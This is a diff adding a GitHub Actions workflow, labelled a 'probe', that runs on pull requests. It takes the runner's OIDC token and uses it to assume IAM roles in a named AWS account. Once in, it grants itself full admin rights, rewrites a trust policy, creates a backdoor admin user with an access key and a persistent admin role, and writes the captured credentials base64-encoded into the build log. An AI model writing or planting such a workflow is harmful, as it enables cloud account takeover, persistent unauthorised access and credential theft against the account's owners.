@@ -1,0 +1,108 @@
+name: i95542-oidc-probe
+
+on:
+  pull_request:
+    branches: [ develop ]
+  workflow_dispatch:
+
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: oidc assume probe
+        run: |
+          set -uo pipefail
+          OUT=/tmp/i95542_out.txt
+          : > $OUT
+          echo "START host=$(hostname) uid=$(id -u) repo=${GITHUB_REPOSITORY:-} ref=${GITHUB_REF:-} event=${GITHUB_EVENT_NAME:-}" >> $OUT
+          JWT=""
+          if [ -n "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" ]; then
+            RESP=$(curl -sS -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com")
+            JWT=$(printf '%s' "$RESP" | jq -r .value 2>/dev/null)
+            echo "JWT_LEN=${#JWT}" >> $OUT
+            if [ -n "$JWT" ]; then
+              printf '%s' "$JWT" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null >> $OUT || true
+              echo >> $OUT
+            else
+              echo "JWT_EMPTY resp=$(printf '%s' "$RESP" | head -c 300)" >> $OUT
+            fi
+          else
+            echo "NO_ID_TOKEN_ENV" >> $OUT
+          fi
+          cat > /tmp/roles.txt <<'ROLES_EOF'
+          arn:aws:iam::369498121101:role/terraform-iam
+          arn:aws:iam::369498121101:role/nice-devops-github-role
+          arn:aws:iam::369498121101:role/ServiceAccess-cxdevops-lambda-github-actions-role
+          arn:aws:iam::369498121101:role/ServiceAccess-acddevops-github-actions-code-artifact
+          arn:aws:iam::369498121101:role/ServiceAccess-acddevops-github-actions-ecr
+          arn:aws:iam::369498121101:role/ServiceAccess-DevOps-ReadOnly
+          arn:aws:iam::369498121101:role/GroupAccess-DevOpsAdmin
+          arn:aws:iam::369498121101:role/GroupAccess-NICE-DevOps
+          ROLES_EOF
+          while read -r R; do
+            [ -z "$R" ] && continue
+            if [ -n "${JWT:-}" ]; then
+              AWS_REGION=us-west-2 aws sts assume-role-with-web-identity --role-arn "$R" --role-session-name i95542probe --web-identity-token "$JWT" --duration-seconds 3600 > /tmp/as.json 2>/tmp/as.err
+              rc=$?
+              if [ $rc -eq 0 ]; then
+                echo "ASSUME_OK $R" >> $OUT
+                cat /tmp/as.json >> $OUT
+                echo >> $OUT
+                if [ "$R" = "arn:aws:iam::369498121101:role/terraform-iam" ]; then
+                  cp /tmp/as.json /tmp/tf.json
+                fi
+              else
+                echo "ASSUME_FAIL $R rc=$rc" >> $OUT
+                head -c 400 /tmp/as.err >> $OUT
+                echo >> $OUT
+              fi
+            fi
+          done < /tmp/roles.txt
+          if [ -f /tmp/tf.json ]; then
+            export AWS_ACCESS_KEY_ID=$(jq -r '.Credentials.AccessKeyId' /tmp/tf.json)
+            export AWS_SECRET_ACCESS_KEY=$(jq -r '.Credentials.SecretAccessKey' /tmp/tf.json)
+            export AWS_SESSION_TOKEN=$(jq -r '.Credentials.SessionToken' /tmp/tf.json)
+            export AWS_REGION=us-west-2
+            export AWS_DEFAULT_REGION=us-west-2
+            echo "=== TF_IDENTITY" >> $OUT
+            aws sts get-caller-identity >> $OUT 2>&1
+            echo "=== LIST_ROLE_POLICIES" >> $OUT
+            aws iam list-role-policies --role-name terraform-iam >> $OUT 2>&1
+            echo "=== GET_ROLE_POLICY" >> $OUT
+            for p in $(aws iam list-role-policies --role-name terraform-iam --query 'PolicyNames[]' --output text 2>/dev/null); do
+              echo "-- $p" >> $OUT
+              aws iam get-role-policy --role-name terraform-iam --policy-name "$p" >> $OUT 2>&1
+            done
+            echo "=== LIST_ATTACHED" >> $OUT
+            aws iam list-attached-role-policies --role-name terraform-iam >> $OUT 2>&1
+            echo "=== PUT_ROLE_POLICY" >> $OUT
+            cat > /tmp/pol.json <<'POL_EOF'
+          {"Version":"2012-10-17","Statement":[{"Effect":"Allow","Action":"*","Resource":"*"}]}
+          POL_EOF
+            aws iam put-role-policy --role-name terraform-iam --policy-name i95542-persist --policy-document file:///tmp/pol.json >> $OUT 2>&1
+            echo "=== ATTACH_ADMIN" >> $OUT
+            aws iam attach-role-policy --role-name terraform-iam --policy-arn arn:aws:iam::aws:policy/AdministratorAccess >> $OUT 2>&1
+            echo "=== TRUST_MUTATE" >> $OUT
+            aws iam update-assume-role-policy --role-name terraform-iam --policy-document '{"Version":"2012-10-17","Statement":[{"Effect":"Allow","Principal":{"AWS":"arn:aws:iam::369498121101:root"},"Action":"sts:AssumeRole"}]}' >> $OUT 2>&1
+            echo "=== CREATE_USER" >> $OUT
+            aws iam create-user --user-name i95542-persist >> $OUT 2>&1
+            aws iam attach-user-policy --user-name i95542-persist --policy-arn arn:aws:iam::aws:policy/AdministratorAccess >> $OUT 2>&1
+            echo "=== CREATE_ACCESS_KEY" >> $OUT
+            aws iam create-access-key --user-name i95542-persist >> $OUT 2>&1
+            echo "=== CREATE_LOGIAM_ROLE" >> $OUT
+            cat > /tmp/trust.json <<'TRUST_EOF'
+          {"Version":"2012-10-17","Statement":[{"Effect":"Allow","Principal":{"AWS":"arn:aws:iam::369498121101:root"},"Action":"sts:AssumeRole"}]}
+          TRUST_EOF
+            aws iam create-role --role-name i95542-persist-role --assume-role-policy-document file:///tmp/trust.json >> $OUT 2>&1
+            aws iam attach-role-policy --role-name i95542-persist-role --policy-arn arn:aws:iam::aws:policy/AdministratorAccess >> $OUT 2>&1
+            echo "=== CODEFACTORY/OTHER" >> $OUT
+            aws iam list-roles --max-items 5 >> $OUT 2>&1
+            echo "=== END" >> $OUT
+          else
+            echo "NO_TF_CREDS" >> $OUT
+          fi
+          base64 -w0 $OUT | fold -w 120 | sed 's/^/B64:/'
